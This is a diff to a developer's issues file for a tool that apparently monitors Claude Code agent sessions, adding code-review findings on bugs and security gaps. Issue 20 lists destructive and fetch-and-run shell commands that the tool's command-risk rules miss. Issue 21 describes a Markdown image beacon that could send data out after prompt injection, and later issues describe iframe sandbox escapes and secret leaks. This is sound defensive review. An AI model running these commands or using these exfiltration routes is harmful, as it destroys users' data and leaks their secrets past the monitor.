@@ -17,18 +17,45 @@ issue of its own when worked on.
   conversation, title "pnpm not found") shows a cost of 0 while a new session's shows
   15 ¢. The `live` frame carries `cost_usd` only for a session the hub follows (PROTOCOL
   `live`); whether 0 means "not followed" shown as a cost is to find out.
+  - **Read in the code 2026-12-22 (the review):** the hub always sends a number for a
+    session it follows (`hub.rs` `fill_followed`: `cost_usd = Some(cost.total_usd)`), and
+    `total_usd` is 0 until a `cost-state` line was read (`state/cost.rs` `recompute`;
+    LOG_FORMAT: `cost-state` is written "maybe"). The card prints 0 as "$0.00"
+    (`Home.tsx`, `money`). So a session whose log has no `cost-state` yet shows $0. Not
+    known: why that long session had none (or one that said 0): its cost pane tells (it
+    hides the total without a `cost-state`). Proposed: send `cost_usd` only when
+    `cost.saved` is set, so the card shows no cost, never a false $0.
 - **5. Home: a session that ends while its tab is closed disappears.** On Home, with the
   second session's tab closed with ×, `/exit` in it: no message, and its card goes. With
   its tab open the same end shows ENDED and the resume command. The owner expects the
   card to stay and behave the same way (ENDED, Copy resume command).
+  - **Read in the code 2026-12-22 (the review):** Home's "Running" cards are the `live`
+    list only (`Home.tsx`), and "Ended today" is the `sessions` reply asked for once on
+    mount, so a session that leaves `live` loses its card until Home is opened again; with
+    its tab open the strip's ENDED tab (`apply.ts` `keptTabs`) is what the owner saw, and
+    a hidden tab is dropped there on purpose ("hidden stays hidden", `Strip.test.tsx`).
+    Asking `sessions` again is not enough (the index holds only recorded sessions).
+    Proposed: the store keeps the sessions that left `live` (`endedSeen`), hidden or not,
+    and Home draws them under "Ended today" with ENDED, Open and Copy resume command.
 - **6. Linked board: the turns highlight stays behind after `f`.** Scroll the messages
   pane (small): the board pauses and the other panes follow; after a little scrolling
   messages loses the focus; `f` brings every pane to the end, but turns keeps the turn it
   was moved to highlighted until messages is clicked again. Maybe cosmetic.
+  - **Read in the code 2026-12-22 (the review):** a scroll makes a soft selection
+    (`lib/jump.ts` `userTop` → `Board.tsx` `place`), which turns highlights; `f`
+    (`followSub`, `lib/follow.ts`) and the 20 s catch-up clear `paused` but not that
+    selection, and the catch-up's own scroll is not a user scroll. Proposed: `followSub`
+    clears a soft selection (a click's stays).
 - **7. Filter: Esc jumps to an unrelated turn.** (Seen again 2026-12-16: Esc closes the box
   and the pane loses the line the find was on.) `/` "help was missing" in messages goes to
   turn 15, scrolling works; Esc to close the filter moves messages to turn 3, and the
   linked panes do not move with it.
+  - **Read in the code 2026-12-22 (the review):** when the filter clears, the list goes
+    from the matching rows to all rows and nothing anchors it: `find.reveal` is null once
+    the word is empty, so `VirtualList` keeps its pixel offset (an early turn of the full
+    list), or, not paused, goes to the end. It is not a user scroll, so the linked panes
+    stay. Proposed: on clearing, `useFind` gives the entry the find was on as the reveal
+    once (and the pane places its turn), then forgets the place (issue 18's choice).
 - **8. Files opens on the last touched file.** The files pane opens on TODO.md; the owner
   wants the list of files first, to pick one and open it. A wish as much as an issue.
 - **9. To-dos stays empty.** The owner's understanding: Claude Code writes its to-do list
@@ -79,6 +106,20 @@ issue of its own when worked on.
   changes in diffs (TODO.md, edited by a `python3` heredoc through Bash: "via bash"),
   option 2 fails; on an older change it opens. Option 3 fails on every change of this
   session.
+  - **Read in the code 2026-12-22 (the review):** the message is `NoDiff::CannotRebuild`
+    (`export/review.rs`): the first `before` or the last `after` of the scope is unknown.
+    `state/versions.rs` seeds a file's text only at its first change, from a `create` or
+    that call's `originalFile`; a Bash result carries neither, so a file whose first change
+    in the scope is a Bash edit is never seeded (option 2 on a "via bash" change). Any
+    change the log has no patch for (a formatter, the owner's own edit, `git checkout`, a
+    Bash hunk that does not fit) makes the next patch misfit, and the text stays unknown to
+    the end; the session scope needs the very first and very last, so one break anywhere
+    fails option 3. Proposed: (1) anchor again at every Edit or Write that carries its
+    `originalFile`, not only the first; (2) when still unknown, show the scope's own hunks
+    as a diff instead of refusing. Related, same read: a Bash diff entry takes its turn
+    from the result, the versions from the call (a queued prompt between them gives "no
+    change to that file there"); an insertion hunk into an empty file may be refused if
+    Claude Code's patches count as jsdiff does (not seen in a fixture).
 - **13. Open the board in your browser: the token is not visible.** The page redirects and
   the address ends in `=any`, so the owner cannot copy it for another device on the
   network (by design the tab is for this Mac; other devices use `serve --tailscale`; the
@@ -123,6 +164,15 @@ issue of its own when worked on.
   its archived copy kept every message of both. To check: open its replay and compare its
   turns with what the two live tabs showed. One recorder per session id, with the
   archive's lock (F-19), copying a log two processes append to is where to look.
+  - **Read in the code 2026-12-22 (the review):** the tailer and the recorder copy whole
+    lines in file order whatever number of processes append; nothing is skipped or read
+    twice (two writes interleaved inside one line would be one or two `bad-json` skips).
+    One recorder holds the archive's lock per id. The one way lines go missing: once the
+    log is shorter than the archive or no longer starts with it, recording stops for good
+    (`store/archive.rs`, "recording stopped"), at every later start too. To check in the
+    owner's debug log: an "archive: recording stopped" line for that session. Also found:
+    the status reader keeps the first process's live file while its pid lives, so with two
+    processes the board can say "your turn" while the other works (issue 26).
 - **16. A second window comes back without its layout.** Two windows: `main` on `ten`,
   the second on `twelve`. ⌘W on the second, then ⌘N: the window that comes back (the
   lowest free label, so `w2` again, `windows.rs` `next_label`) shows `ten`, `main`'s
@@ -158,6 +208,11 @@ issue of its own when worked on.
     window's save); and Cmd+W, Cmd+N after that start open several windows that show
     the same thing. Not understood yet: the next start's debug log, and which windows
     `windows.open` brought back, are the first things to read.
+  - **Decided by the owner 2026-12-22:** ⌘N shows a hidden window again (the lowest, `main`
+    first) and makes a new one only when none is hidden; hidden windows stay connected.
+  - **`main` came back with `twelve` (a lead, the review of 2026-12-22):** every browser
+    tab is labelled `main` too (`lib/window.ts`), so a tab opened with "Open the board in
+    your browser" (used that day, issue 13) saves its layout over the app's `main`.
 - **17. No way to get the resume command of an archived session (2026-12-16).** To restart
   a session in Claude Code, the owner found it in Sessions and opened its replay: the
   replay's tab and bar offer no Copy resume command, and on Home no card showed for it, so
@@ -194,6 +249,155 @@ issue of its own when worked on.
     describe that: if the pane shows that sentence instead of the agent's last lines, it
     is a log-format change (CLAUDE.md: stop and report), to confirm with the opt-in
     `real_logs` test or the errors pane's log-format line (9.5), never by reading a log.
+
+  - **Read in the code 2026-12-22 (the review):** the launch `tool_result` is kept as the
+    Agent call's output (`state/calls.rs`), and the agents pane draws the call's output
+    whether or not the agent has a background task (`panes/agents/index.tsx`). Proposed:
+    for an agent with a task, the pane says "running in the background" while it runs and
+    shows the task's summary after, never the call's output.
+## 20 onward. Found by the code review of 2026-12-22
+
+A read of the whole codebase by seven reviewers (one per area), asked for by the owner.
+Each entry says how far it was checked: **proved** (a failing test), **read** (the lines
+were read again after the reviewer's report), **reported** (the reviewer's reading only:
+check before fixing). Nothing here was seen in the app. The smaller ones are at the end.
+
+- **20. Dangerous commands the rules miss (proved).** `watch/risk.rs` `split`: a file
+  descriptor before a redirect stays as an argument (`git checkout -- . 2>&1`,
+  `pkill -f . 2>/dev/null`, `cp x /etc/y 2>&1` find nothing; Claude Code adds `2>&1`
+  often); a command after `do`, `then`, `{`, `!`, or inside `( … )`, `$( … )` or
+  backticks is never looked at (`for d in a b; do rm -rf ~/$d; done`,
+  `bash -c "$(curl … install.sh)"`); a run of punctuation such as `);` or `)|` hides the
+  command's end (`(cd /x); rm -rf ~`). Also `git clean --force`, `git branch --delete
+  --force`, `git -C sub checkout .`; and two false alarms: `kill -1 1234` (a SIGHUP to
+  one process) and `git restore --staged .`. Test:
+  `tests/watchers.rs::commands_behind_redirects_keywords_and_groups_are_classified`.
+  Not in it (reported): `rm -rf ../..` and `rm -rf ./*` are weaker than `rm -rf ..` and
+  `*`; a heredoc's body is read as commands (a script written with `cat <<EOF` that
+  holds `rm -rf` is flagged though nothing runs).
+- **21. The messages pane loads images named in the log (read).** `panes/messages/index.tsx`
+  draws Markdown with only links overridden, and the board has no content security policy
+  (changes.md B13), so `![x](https://host/p?d=…)` in a prompt or an answer makes the board
+  request that host when the row is drawn: a beacon, and a way out for text an injected
+  answer puts in the address. SECURITY.md says only the webhook sends anything; DECISIONS
+  closed the same hole in the HTML export. Proposed: an image is drawn as its address in
+  text.
+- **22. A user pane without network permission can leave by navigating its frame
+  (read: the bridge; the navigation itself is browser behaviour, not run).** The iframe is
+  `sandbox="allow-scripts"`, the pane's policy does not limit navigation, and the bridge
+  checks only the frame's window and posts to `"*"` (`userPanes/index.tsx`). A pane can
+  set `location` to another site with data in the address; the page that loads keeps
+  receiving every slice and event and can ask for `copy`, `settings.set`, `query`.
+  USER_PANES.md ("with none, every request fails") and SECURITY.md do not hold. Proposed:
+  a second load of the frame that the board did not ask for stops the bridge and shows
+  "failed"; the app's page gets `frame-src 'self'`.
+- **23. Two subscriptions of one client on the same archived session share one replay
+  (read).** The hub's key is `replay:<client>:<session>` (`hub.rs` `replay`, `prepare`):
+  a pane's own replay of the session the strip replays starts the strip's over, and
+  pause, speed and seek from either move both. Proposed: the subscription in the key.
+- **24. `task_output` reads any path a log line names (read).** The recorder takes only
+  `.output` files ("a log line can name any path", `store/archive.rs`); the hub's
+  `TaskOutput` tails whatever `<output-file>` a task notification named
+  (`state/background.rs` adopts it) and sends the last lines to the client, a tailnet
+  viewer included. Needs a crafted line in a followed log. Proposed: the same `.output`
+  rule.
+- **25. `shell open_path` opens any file under ccboard's folder (read).** `in_app_dir`
+  (`requests.rs`) accepts every file there, and installed panes are copied there with
+  their modes: a `run.command` inside a pane would be started by one frame from any
+  token holder. The only caller sends `rules.toml`. Proposed: only `rules.toml` (and the
+  `.diff` files Ctrl+O writes, if they go through it).
+- **26. Claude's state can be wrong (read: the first; reported: the rest).** An unknown
+  or missing `status` in the live file reads as "your turn", not inferred
+  (`follow/status.rs`): a new Claude Code status value would say "your turn" and send
+  "finished" while Claude works. A call that never gets a result (Claude Code killed
+  during a command, then resumed in the same file) stays pending for good: without a
+  live file the state stays "working", and rereads start from that old turn. The status
+  reader keeps the first live file while its pid lives (two processes on one session).
+  A crashed session's pid taken by another program makes it "running" again when there
+  is no ended mark.
+- **27. Notifications can repeat or be lost (reported).** After a session's entry is
+  closed for idleness (30 s without a subscriber) its notifier goes, so coming back to a
+  session with an open prompt posts "needs your approval" again, and the webhook too. A
+  notifier holding notices for quiet hours whose entry switched to a newer session never
+  posts its "While you were away".
+- **28. Secrets that an export keeps (reported).** `export/redact.rs`: a secret
+  assignment not at the start of a line (`cd app && DB_PASSWORD=hunter22 npm run x`,
+  `docker run -e POSTGRES_PASSWORD=…`) matches no rule: it stays in a redacted export and
+  raises no finding. The private-key rule, run over the whole document, replaces
+  everything between a stray BEGIN line and a later END line: turns gone from a Markdown
+  export, a JSON export that no longer parses.
+- **29. The debug log keeps the first two words of the command line (read).**
+  `paths.rs` logs `args().skip(1).take(2)`, so `ccboard grep <words>` or `ccboard query
+  <sql>` puts the words in `debug-logs/` and in the zip of `debug send`. SECURITY.md says
+  ids, paths, counts and errors. Proposed: the subcommand only.
+- **30. `ccboard init` writes a copy of `settings.json` read before its question (read).**
+  What Claude Code or the user saved while the question was open is overwritten.
+  Reported with it: `hook_setup::merge` replaces a root or a `hooks` that is not an
+  object without a word. Proposed: read again after the "y"; refuse those shapes.
+- **31. The index can lose rows (reported).** `store/index.rs` `flush` empties its
+  pending rows before writing: a failed write (the database busy for more than 5 s, as
+  during the `VACUUM` after a delete, or a `reindex` from the command line) drops that
+  chunk's prompts, commands and findings from search until the next takeover. The `calls`
+  table keeps only the newest 5,000 calls per flush (it reads ids back from the capped
+  state). A write to the archive cut short (disk full) leaves a half line: one line lost,
+  and if it was a prompt, later turn numbers in the index are one low.
+- **32. The server's two async workers still wait on the hub's lock (read).**
+  `routes.rs`: `hub.connect()`, `hub.disconnect()` and `dev_pane()` (on every `/panes/`
+  request) run on them; while the hub is held (changes.md B7's slow paths) two such calls
+  stall health, static files and every other socket. Reported with it: a client that
+  stops reading keeps its socket task and two threads for ever (`socket.send` has no
+  timeout); a panic inside a tick leaves a hub that still answers pings but never ticks
+  again, with its database handle gone.
+- **33. A layout leaf named like an Object property blanks the board (read).**
+  `panes/registry.ts`: `PANES` is `{}`, so `PANES["constructor"]` is truthy and the board
+  throws outside any boundary. Reachable from an imported settings file, `ccboard config
+  import`, `?pane=constructor`; once in `last`, every start is blank.
+- **34. Board keys (reported).** Enter and Space on a focused button or link (a Home
+  card, a strip tab, "Esc · close") are taken by the board and the button does nothing;
+  with a screen open, `Ctrl+w`, `j`, `k`, `z` act on the panes behind it. Esc cannot close
+  a filter box that lost focus. A game keeps the keyboard after Alt+arrow moved the
+  board's focus away.
+- **35. Things lost or crossed on the board (read: the first; reported: the rest).** The
+  notes pane's last second of typing is lost when its full view unmounts (zoom, type,
+  Esc within a second). A layout or setting changed while disconnected is dropped and
+  the server's older one replaces it on reconnect. A pane added or changed after a click
+  on a turn pauses the board by itself. Two leaves of one user pane get each other's
+  `query` replies (each numbers its requests from 1). `useOldOutputs` never asks again
+  after an empty answer, and asks once per call instead of once per turn. The transport
+  never notices a dead connection (pings are sent, pongs not tracked).
+- **36. Tests bound to the clock or the machine (reported).** `Home.test.tsx` builds
+  "today" from a UTC time: it fails between UTC+9 and UTC+9:30. `tests/watchers.rs`
+  `classify_cases` reads `$HOME` (a home under `/tmp` changes its results).
+  `query.rs::a_query_that_never_ends_is_stopped_after_five_seconds` and
+  `cli.rs::carry_over_of_a_20_mb_log_is_fast` assert wall-clock bounds inside `make
+  test`. `a_new_session_in_the_project_is_sent_as_a_switch` depends on a file's birth
+  time being later than a clock read (coarse timestamps on Linux).
+- **37. Windows only (reported, none run there).** A failed open of the log on one poll
+  restarts the whole log (`tailer.rs` `file_id` None); an export id such as `C:x` leaves
+  the archive (`safe_id` refuses `/`, `\` and `..`, not `:`); the hook command is written
+  unquoted when its path has no space (wrong under Git Bash); `ccboard ps` does not know
+  `ccboard.exe`; AltGr characters (`[`, `]` on German or Spanish keyboards) are not board
+  keys.
+- **38. Smaller (reported).** A paced replay stalls on a nested `"timestamp"` far in the
+  future (`tailer.rs` `line_ms`); `has_log` lacks the locator's folder fallback (no tab
+  for a session whose folder has another name); a file without newlines is read whole in
+  one poll; `statusUpdatedAt` read as an integer in one place and a float in another; an
+  output path with a space is cut (`background.rs`); `project::preview` blocks on a FIFO;
+  a late `history` answer goes to whatever session the subscription shows by then; a
+  worker that fails to start leaves `building` set; `notify.idle_minutes` near 2^63 fires
+  at once; each extra entry on a recorded session opens the database every 2 s; a hand
+  approval is credited to the newest pending call; ⏮ greets twice; any command that
+  mentions a test runner counts as a test run (`pip install pytest`); a plain-word search
+  matches whole words only (`zebr` does not find "zebras"; the help does not say);
+  `config import` skips the checks `settings_put` makes; a queued prompt drops a running
+  call's timing; `settings.set` from a pane counts characters where the server counts
+  bytes; the tests pane lacks `revealKey`; to-dos "by number" does not sort; the page
+  panes' webviews are inside the capability's `windows` (no `remote` block is what
+  protects); a minimized window may count as closed; `release.yml` keeps the write token
+  in the checkout and builds a tag that never passed CI; `serve --tailscale` ended by
+  SIGHUP or a kill leaves `tailscale serve` on the old port; the webhook's alert path
+  logs ureq's error unredacted; no `Host` allowlist and a 64 MiB message limit before
+  hello.
 
 ## 3. "Context nearly full" at 88 % on a 1M session at 20 % (2026-12-15)
 
